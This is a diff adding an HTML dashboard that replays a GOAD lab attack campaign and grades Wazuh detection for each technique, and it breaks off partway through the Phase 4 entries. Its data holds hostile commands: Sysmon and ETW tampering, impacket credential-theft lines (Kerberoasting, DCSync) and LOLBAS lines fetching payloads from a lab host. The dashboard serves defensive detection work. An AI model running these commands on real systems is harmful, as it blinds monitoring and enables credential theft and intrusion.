@@ -1,0 +1,750 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>GOAD Attack Simulation — Detection Replay</title>
+<style>
+/* GOAD Attack Simulation Replay — SOC console aesthetic */
+
+:root{
+  --bg:#0d1117; --panel:#11161e; --panel2:#151c26; --line:#1e2733; --line2:#2a3646;
+  --ink:#dbe7f3; --dim:#8a9bb0; --faint:#5a6a7d;
+  --det:#00ff9d; --mis:#ff4444; --par:#ffaa00; --na:#60728a;
+  --p1:#f6a04d; --p2:#ff5757; --p3:#b084f5; --p4:#c1121f;
+  --mono:"SF Mono",ui-monospace,Consolas,"Roboto Mono",monospace;
+  --sans:"Inter","Segoe UI",system-ui,-apple-system,Arial,sans-serif;
+}
+
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{
+  background:
+    radial-gradient(1100px 520px at 88% -8%, #12202e 0%, transparent 62%),
+    radial-gradient(900px 480px at 4% 0%, #1a1226 0%, transparent 58%),
+    var(--bg);
+  color:var(--ink); font-family:var(--sans); font-size:14px; line-height:1.5;
+  -webkit-font-smoothing:antialiased;
+  padding-bottom:60px;
+}
+
+/* ── header ───────────────────────────────────────────── */
+.hdr{display:flex;justify-content:space-between;align-items:flex-start;gap:20px;
+  max-width:1180px;margin:0 auto;padding:26px 20px 12px;flex-wrap:wrap}
+.kicker{font-family:var(--mono);font-size:10.5px;letter-spacing:2.4px;text-transform:uppercase;
+  color:var(--det);font-weight:700;margin-bottom:6px}
+.hdr h1{font-size:27px;margin:0 0 6px;letter-spacing:-.4px;line-height:1.1;
+  background:linear-gradient(90deg,#eaf5ff,#8fc4ee);-webkit-background-clip:text;
+  background-clip:text;-webkit-text-fill-color:transparent}
+.lede{color:var(--dim);font-size:13px;max-width:660px;margin:0}
+.hdr-r{display:flex;gap:8px;align-items:center;padding-top:6px}
+
+.btn{font-family:var(--sans);font-size:12.5px;font-weight:700;border-radius:8px;
+  padding:8px 15px;cursor:pointer;border:1px solid var(--line2);
+  background:#131b25;color:var(--ink);transition:.15s}
+.btn:hover{border-color:#2f4a63}
+.btn.primary{background:var(--det);border-color:var(--det);color:#04170f}
+.btn.primary:hover{filter:brightness(1.08)}
+.btn.ghost{background:transparent;border-color:transparent;color:var(--faint);
+  font-size:16px;padding:4px 9px}
+.btn.ghost:hover{color:var(--ink)}
+
+/* ── metric tiles ─────────────────────────────────────── */
+.tiles{display:grid;grid-template-columns:repeat(5,1fr);gap:10px;
+  max-width:1180px;margin:6px auto 0;padding:0 20px}
+@media(max-width:820px){.tiles{grid-template-columns:repeat(2,1fr)}}
+.tile{background:linear-gradient(180deg,var(--panel),var(--panel2));
+  border:1px solid var(--line);border-radius:11px;padding:12px 13px}
+.tile .tn{font-family:var(--mono);font-size:25px;font-weight:800;line-height:1;letter-spacing:-.5px}
+.tile .tl{font-size:9px;text-transform:uppercase;letter-spacing:.9px;color:var(--faint);
+  margin-top:6px;font-weight:700}
+.tile .tsub{font-size:10.5px;color:var(--faint);margin-top:3px;font-family:var(--mono)}
+
+/* ── conflict banner ──────────────────────────────────── */
+.conflict{max-width:1180px;margin:14px auto 0;padding:11px 15px;display:flex;gap:11px;
+  background:linear-gradient(180deg,#1a1508,#12100a);border:1px solid #4a3c14;
+  border-left:4px solid var(--par);border-radius:10px;font-size:12.5px;color:var(--dim)}
+.conflict b{color:#ffe08a;font-family:var(--mono)}
+.conflict code{font-family:var(--mono);font-size:11px;color:#9fbfd8}
+.cf-ico{font-size:17px;color:var(--par);line-height:1.2}
+
+/* ── filters ──────────────────────────────────────────── */
+.filters{display:flex;gap:20px;flex-wrap:wrap;align-items:center;
+  max-width:1180px;margin:18px auto 6px;padding:0 20px}
+.fgroup{display:flex;align-items:center;gap:5px;flex-wrap:wrap}
+.flabel{font-size:9.5px;text-transform:uppercase;letter-spacing:1.1px;color:var(--faint);
+  font-weight:800;margin-right:3px}
+.fbtn{font-size:11.5px;font-weight:700;border:1px solid var(--line2);background:#101821;
+  color:var(--dim);border-radius:999px;padding:5px 12px;cursor:pointer;transition:.15s}
+.fbtn:hover{color:var(--ink);border-color:#31465c}
+.fbtn.on{border-color:var(--det);color:var(--det);background:#0d2419}
+.searchwrap{flex:1;min-width:220px}
+#search{width:100%;background:#0c131b;border:1px solid var(--line2);border-radius:8px;
+  padding:7px 12px;color:var(--ink);font-family:inherit;font-size:12.5px;outline:none}
+#search:focus{border-color:var(--det)}
+#search::placeholder{color:var(--faint)}
+
+/* ── timeline ─────────────────────────────────────────── */
+.timeline{max-width:1180px;margin:0 auto;padding:14px 20px 30px}
+
+.phase{margin:22px 0 6px}
+.phase-h{display:flex;align-items:center;gap:11px;margin:0 0 12px;
+  font-size:11.5px;text-transform:uppercase;letter-spacing:1.7px;font-weight:800}
+.phase-h::after{content:"";flex:1;height:1px;background:var(--line)}
+.phase-h .pdot{width:9px;height:9px;border-radius:2px;flex:0 0 auto}
+.p1 .phase-h{color:var(--p1)} .p1 .pdot{background:var(--p1)}
+.p2 .phase-h{color:var(--p2)} .p2 .pdot{background:var(--p2)}
+.p3 .phase-h{color:var(--p3)} .p3 .pdot{background:var(--p3)}
+.p4 .phase-h{color:var(--p4)} .p4 .pdot{background:var(--p4)}
+.phase-h .pcount{font-family:var(--mono);font-size:10px;color:var(--faint);
+  letter-spacing:.3px;font-weight:600;text-transform:none}
+
+/* one technique */
+.step{display:grid;grid-template-columns:46px 1fr auto;gap:13px;align-items:start;
+  background:var(--panel);border:1px solid var(--line);border-left:3px solid var(--line2);
+  border-radius:10px;padding:11px 13px;margin:7px 0;
+  opacity:0;transform:translateY(7px);transition:opacity .34s ease,transform .34s ease,border-color .2s}
+.step.in{opacity:1;transform:none}
+.step.detected{border-left-color:var(--det)}
+.step.partial{border-left-color:var(--par)}
+.step.missed{border-left-color:var(--mis)}
+.step.na{border-left-color:var(--na);opacity:.62}
+.step.na.in{opacity:.62}
+.step:hover{background:#141b25;border-color:var(--line2)}
+.step.clickable{cursor:pointer}
+
+.rid{font-family:var(--mono);font-size:11px;font-weight:800;color:var(--faint);
+  background:#0c1219;border:1px solid var(--line2);border-radius:6px;
+  padding:5px 0;text-align:center;letter-spacing:.3px}
+.step.detected .rid{color:var(--det);border-color:#12402f}
+.step.partial .rid{color:var(--par);border-color:#4a3c14}
+.step.missed .rid{color:var(--mis);border-color:#4a1a1a}
+
+.sname{font-size:13.5px;font-weight:700;line-height:1.25;margin-bottom:3px}
+.smeta{display:flex;gap:7px;flex-wrap:wrap;align-items:center;
+  font-family:var(--mono);font-size:10px;color:var(--faint)}
+.chip{border:1px solid var(--line2);border-radius:5px;padding:1px 6px;color:var(--dim)}
+.chip.rule{color:#8fc4ee;border-color:#27405b}
+
+/* verdict + corrected verdict side by side */
+.verdicts{display:flex;gap:6px;align-items:center;justify-content:flex-end;flex-wrap:wrap}
+.vg{display:flex;flex-direction:column;align-items:flex-end;gap:2px}
+.vg .vlab{font-family:var(--mono);font-size:8px;letter-spacing:.7px;text-transform:uppercase;
+  color:var(--faint)}
+.tag{font-family:var(--mono);font-size:9.5px;font-weight:800;letter-spacing:.5px;
+  border-radius:5px;padding:3px 8px;white-space:nowrap;border:1px solid}
+.t-det{background:#0b2419;color:var(--det);border-color:#12402f}
+.t-par{background:#241d08;color:var(--par);border-color:#4a3c14}
+.t-mis{background:#240b0b;color:var(--mis);border-color:#4a1a1a}
+.t-na{background:#151c26;color:var(--na);border-color:var(--line2)}
+.arrowmark{font-family:var(--mono);color:var(--par);font-size:12px;font-weight:800}
+
+.cause{display:inline-block;font-size:9.5px;font-weight:700;letter-spacing:.4px;
+  text-transform:uppercase;padding:2px 7px;border-radius:4px;
+  background:#101821;border:1px solid var(--line2);color:var(--faint)}
+.cause.c-config{color:#7fd4ff;border-color:#1d3d4d}
+.cause.c-rule{color:#c9a3ff;border-color:#372a4d}
+.cause.c-platform{color:#ffb066;border-color:#4a3418}
+.cause.c-structural{color:#ff8080;border-color:#4a1f1f}
+.cause.c-prevention{color:var(--det);border-color:#12402f}
+
+.empty{color:var(--faint);text-align:center;padding:44px 10px;font-size:13px}
+
+/* ── drawer ───────────────────────────────────────────── */
+.scrim{position:fixed;inset:0;background:#04070bcc;opacity:0;pointer-events:none;
+  transition:.2s;z-index:60}
+.scrim.on{opacity:1;pointer-events:auto}
+.drawer{position:fixed;top:0;right:0;height:100%;width:min(600px,96vw);
+  background:linear-gradient(180deg,#101821,#0b1119);border-left:1px solid var(--line2);
+  box-shadow:-24px 0 70px -24px #000;z-index:61;transform:translateX(102%);
+  transition:transform .26s cubic-bezier(.4,0,.2,1);display:flex;flex-direction:column}
+.drawer.on{transform:none}
+.dw-head{display:flex;justify-content:space-between;align-items:flex-start;gap:12px;
+  padding:16px 18px 12px;border-bottom:1px solid var(--line)}
+.dw-kicker{font-family:var(--mono);font-size:10px;letter-spacing:1.6px;color:var(--det);
+  text-transform:uppercase;font-weight:700;margin-bottom:4px}
+.dw-head h2{margin:0;font-size:17px;line-height:1.2}
+.dw-body{padding:14px 18px 34px;overflow-y:auto;font-size:13px;color:var(--dim)}
+.dlab{font-size:9.5px;text-transform:uppercase;letter-spacing:1.2px;color:var(--faint);
+  font-weight:800;margin:16px 0 6px}
+.dlab:first-child{margin-top:0}
+.dbody-t{color:var(--ink);font-size:13px}
+.dcmd{font-family:var(--mono);font-size:11px;background:#06101a;border:1px solid var(--line);
+  border-left:3px solid #27405b;border-radius:6px;padding:9px 11px;color:#bfe0ff;
+  white-space:pre-wrap;word-break:break-word;margin:6px 0}
+.drow{display:grid;grid-template-columns:1fr 1fr;gap:9px;margin:8px 0}
+.dbox{background:#0c131b;border:1px solid var(--line);border-radius:8px;padding:9px 11px}
+.dbox .dh{font-size:9px;text-transform:uppercase;letter-spacing:.8px;font-weight:800;margin-bottom:4px}
+.dbox.no{background:#1a0d0d;border-color:#3d1a1a} .dbox.no .dh{color:var(--mis)}
+.dbox.yes{background:#0a1712;border-color:#12402f} .dbox.yes .dh{color:var(--det)}
+.dbox.mid{background:#1a1508;border-color:#4a3c14} .dbox.mid .dh{color:var(--par)}
+.dbox p{margin:0;font-size:12px;color:var(--dim)}
+.ul{margin:6px 0;padding-left:17px} .ul li{margin:4px 0;font-size:12.5px}
+.ul li b{color:var(--ink)}
+
+.ftr{max-width:1180px;margin:0 auto;padding:8px 20px 0;border-top:1px solid var(--line);
+  font-size:12px;color:var(--dim)}
+.ftr p{margin:10px 0}
+.ftr .fine{color:var(--faint);font-size:11px}
+.ftr b{color:var(--ink)}
+.ftr code{font-family:var(--mono);font-size:11px}
+
+</style>
+</head>
+<body>
+
+<header class="hdr">
+  <div class="hdr-l">
+    <div class="kicker">GOAD · sevenkingdoms.local · Wazuh 4.14.10</div>
+    <h1>Attack Simulation Replay</h1>
+    <p class="lede">Every technique executed against the lab, what Wazuh recorded, and where the
+      original verdict and the repository-verified verdict disagree.</p>
+  </div>
+  <div class="hdr-r">
+    <button id="replayBtn" class="btn primary" type="button">▶ Replay</button>
+    <button id="resetBtn" class="btn" type="button">↻ Reset</button>
+  </div>
+</header>
+
+<section class="tiles" id="tiles" aria-label="Detection metrics"></section>
+
+<div class="conflict" id="conflictNote" hidden>
+  <span class="cf-ico">⚖</span>
+  <div>
+    <b id="cfCount">0</b> techniques carry a corrected verdict. The left value is the original
+    campaign reading; the right is what <code>ATTACK-COMMAND-MATRIX.md</code> and
+    <code>TECHNICAL-WRITEUP.md</code> establish after re-testing. Rows without a second value
+    were never re-tested.
+  </div>
+</div>
+
+<nav class="filters" id="filters" aria-label="Filters">
+  <div class="fgroup" data-group="verdict">
+    <span class="flabel">Verdict</span>
+    <button class="fbtn on" data-f="all" type="button">All</button>
+    <button class="fbtn" data-f="detected" type="button">Detected</button>
+    <button class="fbtn" data-f="partial" type="button">Partial</button>
+    <button class="fbtn" data-f="missed" type="button">Missed</button>
+    <button class="fbtn" data-f="na" type="button">N/A</button>
+  </div>
+  <div class="fgroup" data-group="phase">
+    <span class="flabel">Phase</span>
+    <button class="fbtn on" data-p="0" type="button">All phases</button>
+    <button class="fbtn" data-p="1" type="button">1 · ETW</button>
+    <button class="fbtn" data-p="2" type="button">2 · AD</button>
+    <button class="fbtn" data-p="3" type="button">3 · LOLBAS</button>
+    <button class="fbtn" data-p="4" type="button">4 · Sensor</button>
+  </div>
+  <div class="fgroup">
+    <label class="searchwrap">
+      <input id="search" type="search" placeholder="Search technique, ATT&CK ID, rule…" autocomplete="off">
+    </label>
+  </div>
+</nav>
+
+<main id="timeline" class="timeline"></main>
+
+<footer class="ftr">
+  <p><b>Reading the badges.</b> <span class="tag t-det">DETECTED</span> a rule fired and was
+  verified against live telemetry · <span class="tag t-par">PARTIAL</span> something fired but
+  under-graded, generic, or only half the chain · <span class="tag t-mis">MISSED</span> telemetry
+  existed and no rule matched · <span class="tag t-na">N/A</span> control blocked the action or it
+  was never executed.</p>
+  <p class="fine">Root causes: <b>Config Gap</b> audit/collection off · <b>Rule Gap</b> no rule
+  covers the event · <b>Platform Limit</b> the sensor cannot see it · <b>Structural Gap</b> no
+  telemetry exists at all · <b>Prevention</b> blocked before execution. Counts are computed from
+  the table below, not hard-coded.</p>
+</footer>
+
+<aside id="drawer" class="drawer" aria-hidden="true" role="dialog" aria-label="Technique detail">
+  <div class="dw-head">
+    <div>
+      <div class="dw-kicker" id="dwKicker">—</div>
+      <h2 id="dwTitle">—</h2>
+    </div>
+    <button id="dwClose" class="btn ghost" type="button" aria-label="Close">✕</button>
+  </div>
+  <div class="dw-body" id="dwBody"></div>
+</aside>
+<div id="scrim" class="scrim"></div>
+
+<script>
+/* GOAD Attack Simulation Replay
+   Renders the campaign timeline. Each technique may carry TWO verdicts:
+     v      — the original campaign reading
+     vFix   — the repository-verified verdict after re-testing
+   Where both exist and differ, the row shows the correction inline rather
+   than silently replacing the original: the page doubles as a corrections log.
+   No inline script, no eval, no innerHTML from remote data. */
+(function () {
+  'use strict';
+
+  /* ── phase metadata ─────────────────────────────────── */
+  var PHASES = {
+    1: { name: 'Phase 1 · ETW bypass testing', cls: 'p1' },
+    2: { name: 'Phase 2 · Active Directory batteries', cls: 'p2' },
+    3: { name: 'Phase 3 · LOLBAS / masquerade', cls: 'p3' },
+    4: { name: 'Phase 4 · Sensor removal ladder', cls: 'p4' }
+  };
+
+  var CAUSES = {
+    'Config Gap':     'c-config',
+    'Rule Gap':       'c-rule',
+    'Platform Limit': 'c-platform',
+    'Structural Gap': 'c-structural',
+    'Prevention':     'c-prevention',
+    '—':              ''
+  };
+
+  /* ── the campaign ───────────────────────────────────── */
+  var DATA = [
+    /* ─────────── PHASE 1 — ETW ─────────── */
+    { id: '1A', phase: 1, name: 'EtwEventWrite NOP patch (0xC3)',
+      attck: 'T1562.006', v: 'missed', cause: 'Platform Limit',
+      cmd: 'VirtualProtect(EtwEventWrite, 1, PAGE_EXECUTE_READWRITE)\nmemcpy(EtwEventWrite, "\\xC3", 1)',
+      did: 'Nothing. The patched child process recorded MORE events than the control — user-mode ETW patching does not blind the kernel driver.',
+      why: 'Sysmon collects through its kernel minifilter and ETW-TI, not the user-mode provider path the patch corrupts.',
+      fix: 'No rule can close this. Detection would require ETW-TI consumer content inspection, which this estate does not run.' },
+
+    { id: '1B', phase: 1, name: 'Autologger Start=0 (registry)',
+      attck: 'T1562.006', v: 'missed', cause: 'Config Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100408 lvl 13',
+      cmd: 'reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\WMI\\Autologger\\EventLog-Sysmon /v Start /t REG_DWORD /d 0',
+      did: 'Original reading: no alert. Re-test with 100216 and 100408 present: the command line matches 100216 at level 14 and the registry value set matches 100408 at level 13.',
+      why: 'The original run predates the EID 13 registry rules. The event was generated the whole time and nothing keyed on it.',
+      fix: 'Already fixed by 100216 (fltmc/sc stop command line) and 100408 (EID 13 + Autologger path + DWORD detail).' },
+
+    { id: '1C', phase: 1, name: 'ScriptBlockLogging suppression',
+      attck: 'T1562.006', v: 'missed', cause: 'Rule Gap',
+      cmd: 'reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging /v EnableScriptBlockLogging /t REG_DWORD /d 0',
+      did: 'Nothing fired. The write lands in Sysmon EID 13, which ships, but no rule matches this key path.',
+      why: 'No rule keys on the ScriptBlockLogging policy path. Detection is a rule-space problem, not a telemetry one.',
+      fix: 'Add an EID 13 rule on targetObject ~ ScriptBlockLogging with details 0x00000000, level 13.' },
+
+    { id: '1D', phase: 1, name: 'logman stop "SYSMON TRACE"',
+      attck: 'T1562.006', v: 'missed', cause: 'Rule Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100404 lvl 12',
+      cmd: 'logman stop "SYSMON TRACE" -ets',
+      did: 'Cosmetic only — Sysmon kept writing. Command line did not match any rule at the time. 100404 now keys EID 1 command lines containing logman.',
+      why: 'The stop is harmless to collection, but the attempt is a tamper signal in its own right and is now graded.',
+      fix: 'Covered by 100404. Consider adding -ets specifically to a higher level if the noise floor allows.' },
+
+    { id: '1E', phase: 1, name: 'Disable Sysmon channel (wevtutil sl)',
+      attck: 'T1562.002', v: 'missed', cause: 'Structural Gap',
+      cmd: 'wevtutil sl Microsoft-Windows-Sysmon/Operational /e:false',
+      did: 'Channel disabled. 100405 exists but keys on EID 1, which cannot be written once the channel is off — the change destroys its own evidence.',
+      why: '0 of 62 EID 1 events in the window were the wevtutil call itself. The sensor goes quiet before it can report the cause.',
+      fix: 'No in-band rule can close this. Needs an external sensor or the manager-side absence monitor (B-spec): alert when a channel that normally emits goes to zero.' },
+
+    { id: '1F', phase: 1, name: 'sc stop Sysmon64',
+      attck: 'T1562.001', v: 'na', cause: 'Prevention', reTested: true,
+      vFix: 'detected', ruleFix: '100214 lvl 12 (re-parented)',
+      cmd: 'sc stop Sysmon64',
+      did: 'DENIED at local admin and at SYSTEM — Sysmon self-protects. The attempt itself is graded once 100214 is reachable.',
+      why: '100214 had an unsatisfiable <if_group> where it sat, so it could never fire. A placement bug, not a logic bug.',
+      fix: 'Re-parent 100214 so its parent group resolves; then the denied stop is a level 12 signal.' },
+
+    { id: '1G', phase: 1, name: 'Surface D — kernel / DKOM',
+      attck: 'T1014', v: 'na', cause: 'Platform Limit',
+      cmd: '— not attempted',
+      did: 'Out of scope. Requires a kernel primitive the campaign did not develop.',
+      why: 'Recorded so it is not later mistaken for an untested detection gap.',
+      fix: 'N/A.' },
+
+    /* ─────────── PHASE 2 — AD ─────────── */
+    { id: '2A', phase: 2, name: 'Kerberos user enumeration',
+      attck: 'T1087.002', v: 'detected', cause: '—', rule: '100340', level: 13,
+      cmd: 'impacket-GetNPUsers sevenkingdoms.local/ -usersfile users.txt -dc-ip 192.168.56.10',
+      did: '100340 fired: repeated AS-REQ for principals that do not exist.',
+      why: 'Volume of failed AS-REQ against unresolvable principals is a reliable enumeration signal.',
+      fix: 'Working as intended.' },
+
+    { id: '2B', phase: 2, name: 'RID cycling (lookupsid)',
+      attck: 'T1087.002', v: 'detected', cause: '—', rule: '100374', level: 13,
+      cmd: 'lookupsid.py sevenkingdoms.local/vagrant:****@192.168.56.10 0-5000',
+      did: '100374 fired on the 4625 burst the RID sweep generates.',
+      why: 'Brute-guessing RIDs produces many failed auths in a short window.',
+      fix: 'Working as intended.' },
+
+    { id: '2C', phase: 2, name: 'Password spray',
+      attck: 'T1110.003', v: 'detected', cause: '—', rule: '100374', level: 13,
+      cmd: 'crackmapexec smb 192.168.56.10 -u users.txt -p **** --pass-pol',
+      did: '100374 fired once the spray crossed 10 failures/hour.',
+      why: 'One password across many accounts stays under per-account lockout; only the sustained pattern is caught.',
+      fix: 'Working as intended. A careful one-guess-per-account spray stays below the gate by design.' },
+
+    { id: '2D', phase: 2, name: 'AS-REP roasting',
+      attck: 'T1558.004', v: 'missed', cause: 'Structural Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100370 lvl 5', levelFix: 5,
+      cmd: 'impacket-GetNPUsers north.sevenkingdoms.local/eddard.stark:**** -dc-ip 192.168.56.11 -request',
+      did: 'Original reading: zero alerts, recorded as a structural gap. Re-test: 4771 fires and 100370 grades it — the rule had been shadowed.',
+      why: '4776/4771 were being consumed by level-0 rules 100160/100161 before they reached the custom tree. Re-parenting exposed them. The "no telemetry" conclusion was wrong.',
+      fix: 'Already fixed by the re-parent. Consider raising 100370 above level 5 for AS-REP specifically — it is currently the lowest actionable grade in the Kerberos set.' },
+
+    { id: '2E', phase: 2, name: 'Kerberoasting',
+      attck: 'T1558.003', v: 'missed', cause: 'Structural Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100104 lvl 10', levelFix: 10,
+      cmd: 'impacket-GetUserSPNs sevenkingdoms.local/vagrant:**** -dc-ip 192.168.56.10 -request',
+      did: 'Original reading: zero alerts, "TGS-REQ not monitored". Re-test: 100104 had been catching it all along — 4769 for any service account not in the machine$/krbtgt allowlist.',
+      why: 'The draft never queried which rule consumed its 4769 events. 100344 was keyed on SPN format while the field carries the account name, so that rule could never match; 100104 was doing the work.',
+      fix: 'Already covered. Add child 100510 lvl 12 for 4769 with etype 0x17 (RC4) to distinguish high-value crackable tickets from routine AES.' },
+
+    { id: '2F', phase: 2, name: 'DCSync (DRSUAPI)',
+      attck: 'T1003.006', v: 'detected', cause: '—', rule: '100102', level: 14,
+      cmd: 'secretsdump.py -just-dc sevenkingdoms.local/Administrator:****@192.168.56.10',
+      did: '100102 fired on 4662 carrying the replication GUIDs, with subjectUserName negated against machine accounts.',
+      why: 'Replication rights are unusual outside DC-to-DC traffic; the negation keeps routine machine replication quiet.',
+      fix: 'Working as intended. Known blind spot: DCSync from a $-suffixed principal is negated away by design.' },
+
+    { id: '2G', phase: 2, name: 'Shadow credentials',
+      attck: 'T1556', v: 'detected', cause: '—', rule: '100260', level: 16,
+      cmd: 'certipy shadow add -username vagrant@sevenkingdoms.local -password **** -account "KINGSLANDING$"',
+      did: '100260 fired: 5136 with attributeLDAPDisplayName msDS-KeyCredentialLink and operationType Value Added.',
+      why: 'Key credentials on an account are PKINIT-usable and survive password resets — a high-confidence tamper signal.',
+      fix: 'Working as intended.' },
+
+    { id: '2H', phase: 2, name: 'WMI event subscription persistence',
+      attck: 'T1546.003', v: 'missed', cause: 'Rule Gap', reTested: true,
+      vFix: 'partial', ruleFix: '100192/100193 lvl 11',
+      cmd: 'Register-WmiEvent -Query "SELECT * FROM __InstanceCreationEvent …" -Action { … }',
+      did: 'EID 19/20/21 all ship. The original table said no rule covers them; 100192/100193 do grade the scheduled-task and process-creation side of the chain, but the WMI triad itself is still only partially covered.',
+      why: 'Perfect telemetry, incomplete rule coverage. The gap is narrower than "zero rules" but real for the filter/consumer EIDs.',
+      fix: 'Add explicit EID 19 (filter), 20 (consumer) and 21 (binding) rules — the volume is low, so a level 12 rule on any of the three is affordable.' },
+
+    { id: '2I', phase: 2, name: 'Clear Security log',
+      attck: 'T1070.001', v: 'partial', cause: 'Rule Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100142 lvl 16 · 100219 lvl 15',
+      cmd: 'wevtutil cl Security',
+      did: 'Originally caught only at level 5 via stock 63103 — below the dashboard display floor, so effectively invisible. 1102 now routes through 100142 at level 16 after re-parenting to 63103.',
+      why: 'The event existed; it was graded too low to surface. A severity defect, not a coverage defect.',
+      fix: 'Already fixed. Bypass still open: clearing the Application log walks past 100219, which filters channel=System, and erases its own 104 record.' },
+
+    { id: '2J', phase: 2, name: 'Reverse SSH tunnels (5 concurrent, SOCKS)',
+      attck: 'T1572', v: 'missed', cause: 'Structural Gap',
+      cmd: 'ssh -R 2389:127.0.0.1:389 -D 1080 vagrant@192.168.56.3',
+      did: '67 Sysmon EID 3 events to port 22, zero rules. LDAP arriving through the tunnel is attributed to [::1] by the DC, so 1644 cannot name the origin.',
+      why: 'The source IP is laundered to loopback before the DC ever writes the event. No amount of rule logic recovers an address that was never recorded.',
+      fix: 'Rule 100513 — outbound EID 3 to port 22 is the pre-tunnel tell. Detect the establishment, not the tunnelled traffic.' },
+
+    { id: '2K', phase: 2, name: 'BloodHound through the tunnel',
+      attck: 'T1069.002', v: 'partial', cause: 'Rule Gap', rule: '100354', level: 13,
+      cmd: 'bloodhound-python -d sevenkingdoms.local -u vagrant -p **** -c All -ns 192.168.56.10',
+      did: '100354 fired on directory-read volume — rate-based, not technique-based. It cannot distinguish enumeration from a legitimate bulk read.',
+      why: 'The rule measures how much, not what. Volume gates catch sustained enumeration and miss low-and-slow entirely.',
+      fix: 'Pair the volume rule with 100350 (unsigned bind) so a Linux-origin enumeration has two independent signals.' },
+
+    /* ─────────── PHASE 3 — LOLBAS ─────────── */
+    { id: '3A', phase: 3, name: '20 vendor masquerades (Teams, OneDrive, Zoom…)',
+      attck: 'T1036.005', v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'Copy-Item C:\\Windows\\System32\\cmd.exe "$env:LOCALAPPDATA\\Microsoft\\Teams\\current\\Teams.exe" -Force',
+      did: 'Caught, but by coincidence: generic process-creation at level 4, not by any originalFileName vs image comparison.',
+      why: 'The event carries both image and originalFileName. Nothing correlates them, so the masquerade itself is invisible.',
+      fix: 'Wazuh XML cannot compare two fields — this needs a manager-side post-processor: alert when image ends with originalFileName but is not under System32.' },
+
+    { id: '3B', phase: 3, name: 'mshta execution', attck: 'T1218.005',
+      v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'mshta http://192.168.56.3/payload.hta', did: 'Generic process-creation only, level 4.', why: 'No LOLBAS-specific rule for mshta.', fix: 'Dedicated level 10 rule on image ~ mshta.exe.' },
+    { id: '3C', phase: 3, name: 'rundll32', attck: 'T1218.011',
+      v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication"', did: 'Generic only.', why: 'No rule for rundll32 with a javascript: or url.dll argument.', fix: 'Level 10 on rundll32 with javascript: / scrobj.dll in the command line.' },
+    { id: '3D', phase: 3, name: 'certutil -decode', attck: 'T1140',
+      v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'certutil -decode payload.b64 payload.exe', did: 'Generic only.', why: 'No certutil decode rule.', fix: 'Level 10 on certutil with -decode / -urlcache.' },
+    { id: '3E', phase: 3, name: 'bitsadmin /transfer', attck: 'T1197',
+      v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'bitsadmin /transfer j http://192.168.56.3/p.exe C:\\p.exe', did: 'Generic only.', why: 'No BITS rule.', fix: 'Level 10 on bitsadmin /transfer.' },
+    { id: '3F', phase: 3, name: 'forfiles /c', attck: 'T1218',
+      v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'forfiles /p C:\\ /m *.txt /c "cmd /c calc.exe"', did: 'Generic only.', why: 'No rule for forfiles spawning a child.', fix: 'Level 10 on forfiles with /c and a child process.' },
+    { id: '3G', phase: 3, name: 'pcalua -a', attck: 'T1218',
+      v: 'partial', cause: 'Rule Gap', rule: '92052', level: 4,
+      cmd: 'pcalua.exe -a C:\\Windows\\System32\\calc.exe', did: 'Generic only.', why: 'No pcalua rule.', fix: 'Level 10 on pcalua -a.' },
+
+    { id: '3H', phase: 3, name: 'regsvr32', attck: 'T1218.010', v: 'na', cause: 'Prevention',
+      cmd: 'regsvr32 /s /n /u /i:http://192.168.56.3/x.sct scrobj.dll',
+      did: 'Did not execute — blocked by WDAC / AppLocker policy.', why: 'Prevention is not detection. Recorded so it is not miscounted as a coverage win.', fix: 'N/A — the control held.' },
+    { id: '3I', phase: 3, name: 'installutil', attck: 'T1218.004', v: 'na', cause: 'Prevention',
+      cmd: 'installutil.exe /logfile= /LogToConsole=false /U C:\\evil.dll',
+      did: 'Did not execute — blocked.', why: 'Prevention only.', fix: 'N/A.' },
+
+    { id: '3J', phase: 3, name: 'AMSI bypass battery', attck: 'T1562.001', v: 'na', cause: 'Prevention',
+      cmd: 'Invoke-… (7-script battery)',
+      did: 'Quarantined before execution. No telemetry was generated because nothing ran.', why: 'Prevention only — the single prevention event in the campaign.', fix: 'N/A. Note that a quarantined script produces no EID 1, so "no alert" here is correct.' },
+
+    /* ─────────── PHASE 4 — SENSOR REMOVAL ─────────── */
+    { id: '4A', phase: 4, name: 'taskkill /F Sysmon64', attck: 'T1562.001', v: 'na', cause: 'Prevention',
+      cmd: 'taskkill /F /IM Sysmon64.exe', did: 'DENIED even at SYSTEM.', why: 'Sysmon self-protection.', fix: 'N/A.' },
+    { id: '4B', phase: 4, name: 'sc stop Sysmon64', attck: 'T1562.001', v: 'na', cause: 'Prevention',
+      cmd: 'sc stop Sysmon64', did: 'DENIED, error 5.', why: 'Service protected.', fix: 'N/A.' },
+
+    { id: '4C', phase: 4, name: 'fltmc unload SysmonDrv', attck: 'T1562.001', v: 'partial', cause: 'Structural Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100216 lvl 14',
+      cmd: 'fltmc unload SysmonDrv',
+      did: 'The unload SUCCEEDS at SYSTEM: EID 1/7/10/13 fall to zero, only EID 3 survives. The act itself is now graded — 100216 fires at level 14 on the command line. What stays unmeasured is the blindness that follows.',
+      why: 'Dual outcome. Detection covers the command; nothing covers the consequence. The original report called this a pure gap, which was half wrong.',
+      fix: 'Keep 100216. Add the consequence rule: process telemetry at zero while network events continue → level 14. That is the manager-side differential in the B-spec.' },
+
+    { id: '4D', phase: 4, name: 'sc config Sysmon64 start=disabled', attck: 'T1562.001', v: 'missed', cause: 'Rule Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100216 lvl 14',
